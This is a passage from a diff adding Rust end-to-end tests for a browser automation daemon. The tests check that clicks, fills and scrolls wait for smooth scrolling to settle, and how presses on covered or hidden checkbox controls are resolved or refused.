+            "onclick=\"window.scrollTo({ top: 1200, behavior: 'smooth' })\">Go</button>",
+            "</body></html>"
+        )
+        .to_string(),
+        _ => "not found".to_string(),
+    };
+    let resp = format!(
+        "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+        body.len()
+    );
+    let _ = stream.write_all(resp.as_bytes()).await;
+}
+
+/// The first input after a load is a click that starts a smooth scroll, before
+/// any settle run has installed its listener. The click still returns only once
+/// the scroll it started has reached its target.
+#[tokio::test]
+#[ignore]
+async fn e2e_click_smooth_scrollto_first_input_after_load() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(CLICK_SMOOTH_SCROLLTO_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        scroll_offset(&mut state, "read-scroll").await,
+        2000,
+        "the click must return once its smooth scroll has settled: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click whose smooth scroll starts in the next animation frame returns only
+/// once that scroll has settled, so no later frame moves the page.
+#[tokio::test]
+#[ignore]
+async fn e2e_click_raf_deferred_smooth_scroll_settles() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(CLICK_RAF_SMOOTH_SCROLLTO_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        scroll_offset(&mut state, "read-scroll").await,
+        1500,
+        "the click must wait for the deferred scroll it started: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click that starts a smooth scroll inside an overflow container returns
+/// only once that container has settled on its target offset.
+#[tokio::test]
+#[ignore]
+async fn e2e_overflow_container_smooth_scroll_settles() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(OVERFLOW_SMOOTH_SCROLLTO_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        evaluate_value(
+            &mut state,
+            "Math.round(document.getElementById('box').scrollTop)"
+        )
+        .await,
+        json!(800),
+        "the click must return once the container's smooth scroll has settled: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// Filling an off-screen input on a smooth-scrolling page waits out the scroll
+/// its focus handler starts, so the offset is already final when `fill` returns.
+#[tokio::test]
+#[ignore]
+async fn e2e_fill_offscreen_input_smooth_focus_scroll_settles() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(SMOOTH_FOCUS_FILL_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "fill", "action": "fill", "selector": "#target", "value": "hello" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        scroll_offset(&mut state, "read-scroll").await,
+        2200,
+        "the fill must return once the focus scroll has settled: {resp}"
+    );
+    assert_eq!(
+        evaluate_value(&mut state, "document.getElementById('target').value").await,
+        json!("hello"),
+        "the fill must land in the off-screen input: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click inside a cross-origin frame that starts a smooth scroll returns only
+/// once that frame has reached its target offset.
+#[tokio::test]
+#[ignore]
+async fn e2e_oopif_click_smooth_scroll_settles() {
+    let (port, _server) = start_click_smooth_oopif_server().await;
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": format!("http://127.0.0.1:{port}/")
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    wait_for_oopif_frame(&mut state, "/child.html").await;
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "frame", "action": "frame", "selector": "#oopif" }),
+            &mut state,
+        )
+        .await,
+    );
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    let resp = execute_command(
+        &json!({ "id": "read", "action": "evaluate", "script": "Math.round(window.scrollY)" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        1200,
+        "the cross-origin frame must settle on its target offset: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A parent page whose iframe holds room to scroll and animates the move.
+const SMOOTH_FRAME_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "html,body{margin:0}body{height:3000px}#f{width:300px;height:200px;border:0}",
+    "</style></head><body><iframe id='f' src='/frame.html'></iframe></body></html>"
+);
+
+/// The iframe document the parent loads, with smooth scrolling of its own.
+const SMOOTH_FRAME_CHILD_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "html{scroll-behavior:smooth}html,body{margin:0}div{height:3000px}",
+    "</style></head><body><div></div></body></html>"
+);
+
+/// Serves the given path and body pairs on one loopback origin, for a test that
+/// needs real HTTP documents instead of a data URL.
+async fn start_firefox_page_server(
+    pages: &'static [(&'static str, &'static str)],
+) -> (u16, tokio::task::JoinHandle<()>) {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = listener.local_addr().unwrap().port();
+    let handle = tokio::spawn(async move {
+        for _ in 0..200 {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                break;
+            };
+            tokio::spawn(async move {
+                let mut buf = vec![0u8; 8192];
+                let n = stream.read(&mut buf).await.unwrap_or(0);
+                let request = String::from_utf8_lossy(&buf[..n]);
+                let path = request
+                    .lines()
+                    .next()
+                    .and_then(|line| line.split_whitespace().nth(1))
+                    .unwrap_or("/");
+                let body = pages
+                    .iter()
+                    .find(|entry| entry.0 == path)
+                    .map(|entry| entry.1)
+                    .unwrap_or("not found");
+                let response = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                    body.len()
+                );
+                let _ = stream.write_all(response.as_bytes()).await;
+            });
+        }
+    });
+
+    (port, handle)
+}
+
+/// A wheel and a keyboard scroll settle before they return, so the offset is
+/// readable on the very next command even though Firefox fires no `scrollend`.
+#[tokio::test]
+#[ignore = "requires FIREFOX_BIN; run serially"]
+async fn e2e_firefox_wheel_and_pagedown_settle_before_return() {
+    required_firefox_binary();
+    let tmp = tempfile::tempdir().unwrap();
+    let _env = firefox_test_environment(tmp.path());
+    let fixture = firefox_fixture().await;
+    let mut state = DaemonState::new();
+    launch_firefox(&mut state, json!({})).await;
+    firefox_open(&mut state, &format!("{}scroll.html", fixture.url)).await;
+
+    let started = std::time::Instant::now();
+    let resp = firefox_command(
+        &mut state,
+        json!({ "id": "wheel", "action": "wheel", "x": 300, "y": 300, "deltaY": 700 }),
+    )
+    .await;
+    let elapsed = started.elapsed();
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert!(
+        elapsed < std::time::Duration::from_millis(1500),
+        "a wheel must settle well inside the cap, not run to it: {elapsed:?} {resp}"
+    );
+    assert_eq!(
+        firefox_scroll_offset(&mut state, "read-wheel").await,
+        700,
+        "wheel must return once its scrolling has settled"
+    );
+
+    assert_eq!(
+        firefox_eval(&mut state, RESET_SCROLL_SCRIPT).await,
+        json!(0),
+        "the reset must land at the top"
+    );
+
+    let resp = firefox_command(
+        &mut state,
+        json!({ "id": "pagedown", "action": "press", "key": "PageDown" }),
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert!(
+        firefox_scroll_offset(&mut state, "read-pagedown").await > 200,
+        "PageDown must move the page before the command returns"
+    );
+
+    firefox_close(&mut state).await;
+}
+
+/// With native smooth scrolling kept on, `scroll` returns only once its
+/// animation reaches the target offset, so the next read sees the new position.
+#[tokio::test]
+#[ignore = "requires FIREFOX_BIN; run serially"]
+async fn e2e_firefox_smooth_scrolling_opt_in_settles_before_return() {
+    required_firefox_binary();
+    let tmp = tempfile::tempdir().unwrap();
+    let _env = firefox_test_environment(tmp.path());
+    let fixture = firefox_fixture().await;
+    let mut state = DaemonState::new();
+    launch_firefox(&mut state, json!({ "smoothScrolling": true })).await;
+    firefox_open(&mut state, &format!("{}scroll.html", fixture.url)).await;
+
+    let resp = firefox_command(
+        &mut state,
+        json!({ "id": "scroll", "action": "scroll", "direction": "down", "amount": 1200 }),
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        firefox_scroll_offset(&mut state, "read-scroll").await,
+        1200,
+        "scroll must return once its smooth animation has settled: {resp}"
+    );
+
+    firefox_close(&mut state).await;
+}
+
+/// A scroll inside a frame waits for that frame's own smooth animation, so the
+/// frame rests on the target offset before the top window is read again.
+#[tokio::test]
+#[ignore = "requires FIREFOX_BIN; run serially"]
+async fn e2e_firefox_frame_smooth_scroll_settles_before_return() {
+    required_firefox_binary();
+    let tmp = tempfile::tempdir().unwrap();
+    let _env = firefox_test_environment(tmp.path());
+    let (port, server) = start_firefox_page_server(&[
+        ("/", SMOOTH_FRAME_PAGE),
+        ("/frame.html", SMOOTH_FRAME_CHILD_PAGE),
+    ])
+    .await;
+    let mut state = DaemonState::new();
+    launch_firefox(&mut state, json!({ "smoothScrolling": true })).await;
+    firefox_open(&mut state, &format!("http://127.0.0.1:{port}/")).await;
+
+    assert_success(&firefox_act(&mut state, "frame", "#f", json!({})).await);
+    let resp = firefox_command(
+        &mut state,
+        json!({ "id": "scroll", "action": "scroll", "direction": "down", "amount": 800 }),
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        firefox_scroll_offset(&mut state, "read-frame").await,
+        800,
+        "the frame must settle on its target offset: {resp}"
+    );
+
+    assert_success(
+        &firefox_command(&mut state, json!({ "id": "main", "action": "mainframe" })).await,
+    );
+    assert_eq!(
+        firefox_scroll_offset(&mut state, "read-top").await,
+        0,
+        "the top window must stay where it was"
+    );
+
+    firefox_close(&mut state).await;
+    server.abort();
+}
+
+/// A click that starts a smooth scroll and leaves `confirm()` open returns
+/// promptly with `dialogOpened`, instead of waiting on the moving page.
+#[tokio::test]
+#[ignore = "requires FIREFOX_BIN; run serially"]
+async fn e2e_firefox_click_starting_scroll_and_prompt_returns_promptly() {
+    required_firefox_binary();
+    let tmp = tempfile::tempdir().unwrap();
+    let _env = firefox_test_environment(tmp.path());
+    let (port, server) =
+        start_firefox_page_server(&[("/", SMOOTH_SCROLL_CONFIRM_CLICK_PAGE)]).await;
+    let mut state = DaemonState::new();
+    launch_firefox(
+        &mut state,
+        json!({ "smoothScrolling": true, "settings": { "no-auto-dialog": true } }),
+    )
+    .await;
+    firefox_open(&mut state, &format!("http://127.0.0.1:{port}/")).await;
+
+    let started = std::time::Instant::now();
+    let resp = firefox_act(&mut state, "click", "#go", json!({})).await;
+    let elapsed = started.elapsed();
+    assert_success(&resp);
+    assert!(
+        elapsed < std::time::Duration::from_millis(2000),
+        "a click that opens a dialog took {elapsed:?}: {resp}"
+    );
+    assert_eq!(
+        get_data(&resp)["dialogOpened"],
+        json!(true),
+        "the click must report the open dialog: {resp}"
+    );
+    assert!(
+        !resp["warning"]
+            .as_str()
+            .unwrap_or_default()
+            .contains("still scrolling"),
+        "an open prompt must not be reported as a still-scrolling warning: {resp}"
+    );
+
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({ "id": "dismiss", "action": "dialog", "response": "dismiss" }),
+        )
+        .await,
+    );
+    firefox_close(&mut state).await;
+    server.abort();
+}
+
+// ---------------------------------------------------------------------------
+// Campaign: click and element resolution
+// ---------------------------------------------------------------------------
+
+/// Serves one static page for every request on an ephemeral loopback port.
+async fn campaign_serve(body: &'static str) -> (String, tokio::task::JoinHandle<()>) {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let url = format!(
+        "http://127.0.0.1:{}/",
+        listener.local_addr().unwrap().port()
+    );
+    let server = tokio::spawn(async move {
+        while let Ok((mut stream, _)) = listener.accept().await {
+            tokio::spawn(async move {
+                let mut buffer = vec![0; 4096];
+                let _ = stream.read(&mut buffer).await;
+                let response = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                    body.len(),
+                    body
+                );
+                let _ = stream.write_all(response.as_bytes()).await;
+            });
+        }
+    });
+    (url, server)
+}
+
+async fn campaign_open(state: &mut DaemonState, url: &str) {
+    assert_success(
+        &execute_command(
+            &json!({"id": "launch", "action": "launch", "headless": true}),
+            state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({"id": "nav", "action": "navigate", "url": url}),
+            state,
+        )
+        .await,
+    );
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_campaign_pseudo_element_own_and_foreign_overlay() {
+    let (url, server) = campaign_serve(concat!(
+        "<!doctype html><style>",
+        "#own{position:relative;width:120px;height:40px;margin:20px;border:0}",
+        "#own::after{content:'';position:absolute;inset:0;background:rgba(0,0,0,.15)}",
+        "#covered{position:relative;width:120px;height:40px;margin:20px}",
+        "#cover{position:absolute;inset:0}",
+        "#cover::after{content:'';position:absolute;inset:0;background:rgba(0,0,0,.15)}",
+        "#own-check{position:relative;width:24px;height:24px;margin:20px;appearance:none;background:#eee}",
+        "#own-check::after{content:'';position:absolute;inset:0;background:rgba(0,0,0,.15)}",
+        "</style><body style='margin:0'>",
+        "<button id='own' onclick=\"window.__own=(window.__own||0)+1\">Own</button>",
+        "<div id='covered'><button id='under' onclick=\"window.__under=(window.__under||0)+1\">Under</button>",
+        "<div id='cover'></div></div>",
+        "<label for='own-check'>Own check</label>",
+        "<input id='own-check' type='checkbox'>",
+        "</body>"
+    ))
+    .await;
+
+    let mut state = DaemonState::new();
+    campaign_open(&mut state, &url).await;
+
+    // The element's own ::after covers its center: the press still reaches it.
+    assert_success(
+        &execute_command(
+            &json!({"id": "own", "action": "click", "selector": "#own"}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(&mut state, "own-count", "window.__own || 0", json!(1)).await;
+
+    // The same presses through snapshot refs: the ref path resolves the node
+    // with DOM.resolveNode and runs the receiver relation in the isolated world.
+    let snapshot = execute_command(&json!({"id": "snap", "action": "snapshot"}), &mut state).await;
+    assert_success(&snapshot);
+    let refs = get_data(&snapshot)["refs"]
+        .as_object()
+        .expect("snapshot refs should be an object");
+    let ref_for = |name: &str| {
+        refs.iter()
+            .find(|(_, metadata)| metadata["name"].as_str() == Some(name))
+            .map(|(reference, _)| reference.clone())
+            .unwrap_or_else(|| panic!("no ref named {name}: {snapshot}"))
+    };
+    let own_ref = ref_for("Own");
+    let under_ref = ref_for("Under");
+
+    assert_success(
+        &execute_command(
+            &json!({"id": "own-ref", "action": "click", "selector": format!("@{own_ref}")}),
+            &mut state,
+        )
+        .await,
+    );
+    assert_evaluate(&mut state, "own-ref-count", "window.__own || 0", json!(2)).await;
+
+    // Another element's ::after covers the button: the press is refused.
+    let covered = execute_command(
+        &json!({"id": "under", "action": "click", "selector": "#under"}),
+        &mut state,
+    )
+    .await;
+    assert_eq!(
+        covered["success"], false,
+        "expected a covered button to be refused: {covered}"
+    );
+    assert!(
+        covered["error"]
+            .as_str()
+            .unwrap_or("")
+            .contains("covered by <div#cover>"),
+        "expected the cover in the refusal: {covered}"
+    );
+    assert_evaluate(&mut state, "under-count", "window.__under || 0", json!(0)).await;
+
+    let covered_ref = execute_command(
+        &json!({"id": "under-ref", "action": "click", "selector": format!("@{under_ref}")}),
+        &mut state,
+    )
+    .await;
+    assert_eq!(
+        covered_ref["success"], false,
+        "expected the ref press to be refused: {covered_ref}"
+    );
+    // The ref path hit-tests through CDP, which reports the covering
+    // pseudo-element itself; the refusal names it and never presses it.
+    assert!(
+        covered_ref["error"]
+            .as_str()
+            .unwrap_or("")
+            .contains("covered by <::after>"),
+        "expected the pseudo overlay in the ref refusal: {covered_ref}"
+    );
+    assert_evaluate(
+        &mut state,
+        "under-ref-count",
+        "window.__under || 0",
+        json!(0),
+    )
+    .await;
+
+    // A native checkbox covered by its own ::after: CDP names the pseudo-element
+    // as the receiver, so the strict form relation only accepts it once the
+    // pseudo is normalized to the control that generates it.
+    let checkbox_ref = refs
+        .iter()
+        .find(|(_, metadata)| {
+            metadata["role"].as_str() == Some("checkbox")
+                && metadata["name"].as_str() == Some("Own check")
+        })
+        .map(|(reference, _)| reference.clone())
+        .unwrap_or_else(|| panic!("no checkbox ref named Own check: {snapshot}"));
+    assert_success(
+        &execute_command(
+            &json!({"id": "own-check", "action": "check", "selector": format!("@{checkbox_ref}")}),
+            &mut state,
+        )
+        .await,
+    );
+    let checked = execute_command(
+        &json!({"id": "own-check-state", "action": "ischecked", "selector": "#own-check"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&checked);
+    assert_eq!(get_data(&checked)["checked"], true, "{checked}");
+
+    assert_success(
+        &execute_command(
+            &json!({"id": "own-check-click", "action": "click", "selector": format!("@{checkbox_ref}")}),
+            &mut state,
+        )
+        .await,
+    );
+    let unchecked = execute_command(
+        &json!({"id": "own-check-click-state", "action": "ischecked", "selector": "#own-check"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&unchecked);
+    assert_eq!(get_data(&unchecked)["checked"], false, "{unchecked}");
+
+    assert_success(&execute_command(&json!({"id": "close", "action": "close"}), &mut state).await);
+    server.abort();
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_campaign_clipped_checkbox_wrapper_and_canceled_label_press() {
+    let (url, server) = campaign_serve(concat!(
+        "<!doctype html><body style='margin:0'>",
+        "<div id='wrapped' style='position:absolute;left:20px;top:20px;width:120px;height:40px;background:#ddd'>",
+        "<input id='clip' type='checkbox' style='position:absolute;left:0;top:0;width:40px;height:40px;clip:rect(0,0,0,0);margin:0'>",
+        "</div>",
+        "<label id='vislabel' for='vis' style='position:absolute;left:20px;top:100px;display:block;width:160px;height:40px;background:#eee'>",
+        "<input id='vis' type='checkbox' onclick=\"if (!window.__vis) { window.__vis = 1; event.preventDefault(); }\" ",
+        "style='position:absolute;left:20px;top:100px;width:40px;height:40px;margin:0'>",
+        "<span style='position:absolute;left:20px;top:100px;width:160px;height:40px;display:block'>Covered label</span>",
+        "</label>",
+        "</body>"
+    ))
+    .await;
+
+    let mut state = DaemonState::new();
+    campaign_open(&mut state, &url).await;
+
+    // A clipped nonzero-size checkbox takes no pointer press, and the wrapper
+    // around it must never become the press target.
+    let clipped = execute_command(
+        &json!({"id": "clip", "action": "click", "selector": "#clip"}),
+        &mut state,
+    )
+    .await;
+    assert_eq!(
+        clipped["success"], false,
+        "expected the wrapper press to be refused: {clipped}"
+    );
+    assert!(
+        clipped["error"]
+            .as_str()
+            .unwrap_or("")
+            .contains("covered by <div#wrapped>"),
+        "expected the wrapper in the refusal: {clipped}"
+    );
+    let clip_state = execute_command(
+        &json!({"id": "clip-state", "action": "ischecked", "selector": "#clip"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&clip_state);
+    assert_eq!(get_data(&clip_state)["checked"], false);
+
+    // A visible checkbox whose press point lands on its label: the label
+    // activates it once, so a page that cancels that click must not get a
+    // second, DOM-level click.
+    let canceled = execute_command(
+        &json!({"id": "vis", "action": "check", "selector": "#vis"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&canceled);
+    assert!(
+        canceled
+            .get("warning")
+            .and_then(Value::as_str)
+            .is_some_and(|warning| warning.contains("effect_not_observed")),
+        "expected an effect warning: {canceled}"
+    );
+    let vis_state = execute_command(
+        &json!({"id": "vis-state", "action": "ischecked", "selector": "#vis"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&vis_state);
+    assert_eq!(get_data(&vis_state)["checked"], false);
+
+    assert_success(&execute_command(&json!({"id": "close", "action": "close"}), &mut state).await);
+    server.abort();
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_campaign_click_reaches_hidden_checkbox_label() {
+    let (url, server) = campaign_serve(concat!(
+        "<!doctype html><style>",
+        ".sr-only{position:absolute;width:1px;height:1px;padding:0;margin:-1px;overflow:hidden;clip:rect(0,0,0,0);white-space:nowrap;border:0}",
+        "</style><body style='margin:0'>",
+        "<label for='clip' style='position:absolute;left:20px;top:20px;display:block;width:160px;height:32px;background:#eee'>Clipped terms</label>",
+        "<input id='clip' type='checkbox' style='position:absolute;left:20px;top:20px;width:40px;height:32px;margin:0;clip:rect(0,0,0,0)'>",
+        "<label for='zero' style='position:absolute;left:20px;top:80px;display:block;width:160px;height:32px;background:#eee'>Zero terms</label>",
+        "<input id='zero' type='checkbox' style='position:absolute;left:20px;top:80px;width:0;height:0;opacity:0;margin:0;border:0;padding:0'>",
+        "<label class='sr-only' for='sr'>Screen reader only</label>",
+        "<input id='sr' type='checkbox' style='position:absolute;left:20px;top:140px;width:0;height:0;opacity:0;margin:0;border:0;padding:0'>",
+        "<label for='inset' style='position:absolute;left:20px;top:200px;display:block;width:160px;height:32px;background:#eee;clip-path:inset(0)'>Inset terms</label>",
+        "<input id='inset' type='checkbox' style='position:absolute;left:20px;top:200px;width:0;height:0;opacity:0;margin:0;border:0;padding:0'>",
+        "<label for='poly' style='position:absolute;left:20px;top:260px;display:block;width:160px;height:32px;background:#eee;clip-path:polygon(0 0,100% 0,100% 100%,0 100%)'>Polygon terms</label>",
+        "<input id='poly' type='checkbox' style='position:absolute;left:20px;top:260px;width:0;height:0;opacity:0;margin:0;border:0;padding:0'>",
+        "</body>"
+    ))
+    .await;
+
+    let mut state = DaemonState::new();
+    campaign_open(&mut state, &url).await;
+
+    // `click` reaches the hidden control's label by CSS selector: a clipped
+    // control, a 0x0 one, and a label whose own box a clip-path still paints.
+    for (id, selector) in [
+        ("clip", "#clip"),
+        ("zero", "#zero"),
+        ("inset", "#inset"),
+        ("poly", "#poly"),
+    ] {
+        assert_success(
+            &execute_command(
+                &json!({"id": id, "action": "click", "selector": selector}),
+                &mut state,
+            )
+            .await,
+        );
+        let checked = execute_command(
+            &json!({"id": format!("{id}-state"), "action": "ischecked", "selector": selector}),
+            &mut state,
+        )
+        .await;
+        assert_success(&checked);
+        assert_eq!(get_data(&checked)["checked"], true, "{selector}: {checked}");
+    }
+
+    // The same fallback runs for a snapshot ref.
+    let snapshot = execute_command(&json!({"id": "snap", "action": "snapshot"}), &mut state).await;
+    assert_success(&snapshot);
+    let refs = get_data(&snapshot)["refs"]
+        .as_object()
+        .expect("snapshot refs should be an object");
+    let checkbox_ref = refs
+        .iter()
+        .find(|(_, metadata)| {
+            metadata["role"].as_str() == Some("checkbox")
+                && metadata["name"].as_str() == Some("Clipped terms")
+        })
+        .map(|(reference, _)| reference.clone())
+        .unwrap_or_else(|| panic!("no checkbox ref named Clipped terms: {snapshot}"));
+    assert_success(
+        &execute_command(
+            &json!({"id": "clip-ref", "action": "click", "selector": format!("@{checkbox_ref}")}),
+            &mut state,
+        )
+        .await,
+    );
+    let unchecked = execute_command(
+        &json!({"id": "clip-ref-state", "action": "ischecked", "selector": "#clip"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&unchecked);
+    assert_eq!(get_data(&unchecked)["checked"], false, "{unchecked}");
+
+    // An `sr-only` label is clipped to a 1px stub, so it is never picked: the
+    // press on the wrapper is refused instead of toggling the control.
+    let sr = execute_command(
+        &json!({"id": "sr", "action": "click", "selector": "#sr"}),
+        &mut state,
+    )
+    .await;
+    assert_eq!(
+        sr["success"], false,
+        "expected the sr-only press refusal: {sr}"
+    );
+    assert!(
+        sr["error"].as_str().unwrap_or("").contains("not visible"),
+        "expected the control's own refusal, not a label press: {sr}"
+    );
+    let sr_state = execute_command(
+        &json!({"id": "sr-state", "action": "ischecked", "selector": "#sr"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&sr_state);
+    assert_eq!(get_data(&sr_state)["checked"], false, "{sr_state}");
+
+    assert_success(&execute_command(&json!({"id": "close", "action": "close"}), &mut state).await);
+    server.abort();
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_campaign_hidden_checkbox_label_geometry() {
+    let (url, server) = campaign_serve(concat!(
+        "<!doctype html><body style='margin:0'>",
+        "<label id='lbl' for='hid' style='position:absolute;left:20px;top:20px;display:block;width:160px;height:32px;background:#eee'>Accept terms</label>",
+        "<input id='hid' type='checkbox' style='position:absolute;left:20px;top:20px;width:0;height:0;opacity:0;margin:0;border:0;padding:0'>",
+        "<div style='height:3000px'></div>",
+        "<label id='lbl2' for='hid2' style='position:absolute;left:20px;top:3200px;display:block;width:160px;height:32px;background:#eee'>Far terms</label>",
+        "<input id='hid2' type='checkbox' style='position:absolute;left:20px;top:3200px;width:0;height:0;opacity:0;margin:0;border:0;padding:0'>",
+        "<label id='lbl3' for='hid3' style='position:absolute;left:200px;top:20px;display:block;width:160px;height:32px;background:#eee'>",
+        "<a id='nav' href='/nav' style='display:block;width:160px;height:32px;background:#ddd'>Go</a></label>",
+        "<input id='hid3' type='checkbox' style='position:absolute;left:200px;top:20px;width:0;height:0;opacity:0;margin:0;border:0;padding:0'>",
+        "<label id='lbl4' for='hid4' style='position:absolute;left:200px;top:80px;display:block;width:160px;height:32px;background:#eee'>Canceled</label>",
+        "<input id='hid4' type='checkbox' onclick=\"if (!window.__first) { window.__first = 1; event.preventDefault(); }\" style='position:absolute;left:200px;top:80px;width:0;height:0;opacity:0;margin:0;border:0;padding:0'>",
+        "</body>"
+    ))
+    .await;
+
+    let mut state = DaemonState::new();
+    campaign_open(&mut state, &url).await;
+
+    // A 0x0 checkbox is checked through its visible label.
+    assert_success(
+        &execute_command(
+            &json!({"id": "check1", "action": "check", "selector": "#hid"}),
+            &mut state,
+        )
+        .await,
+    );
+    let checked = execute_command(
+        &json!({"id": "state1", "action": "ischecked", "selector": "#hid"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&checked);
+    assert_eq!(get_data(&checked)["checked"], true);
+
+    // A label below the fold is scrolled into view before its quads are read.
+    assert_success(
+        &execute_command(
+            &json!({"id": "check2", "action": "check", "selector": "#hid2"}),
+            &mut state,
+        )
+        .await,
+    );
+    let far = execute_command(
+        &json!({"id": "state2", "action": "ischecked", "selector": "#hid2"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&far);
+    assert_eq!(get_data(&far)["checked"], true);
+
+    // An interactive child inside the label at the press point is refused.
+    let blocked = execute_command(
+        &json!({"id": "check3", "action": "check", "selector": "#hid3"}),
+        &mut state,
+    )
+    .await;
+    assert_eq!(
+        blocked["success"], false,
+        "expected the label's link to block the press: {blocked}"
+    );
+    assert!(
+        blocked["error"]
+            .as_str()
+            .unwrap_or("")
+            .contains("covered by <a#nav>"),
+        "expected the link in the refusal: {blocked}"
+    );
+    assert_evaluate(&mut state, "path", "location.pathname", json!("/")).await;
+
+    // A label press the page cancels with preventDefault() is not retried as a
+    // DOM click: the checkbox stays unchecked with an effect warning.
+    let canceled = execute_command(
+        &json!({"id": "check4", "action": "check", "selector": "#hid4"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&canceled);
+    assert!(
+        canceled
+            .get("warning")
+            .and_then(Value::as_str)
+            .is_some_and(|warning| warning.contains("effect_not_observed")),
+        "expected an effect warning: {canceled}"
+    );
+    let canceled_state = execute_command(
+        &json!({"id": "state4", "action": "ischecked", "selector": "#hid4"}),
+        &mut state,
+    )
+    .await;
+    assert_success(&canceled_state);
+    assert_eq!(get_data(&canceled_state)["checked"], false);
+
+    assert_success(&execute_command(&json!({"id": "close", "action": "close"}), &mut state).await);
+    server.abort();
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_campaign_semantic_locator_shadow_preorder() {
+    let (url, server) = campaign_serve(concat!(
+        "<!doctype html><body style='margin:0'>",
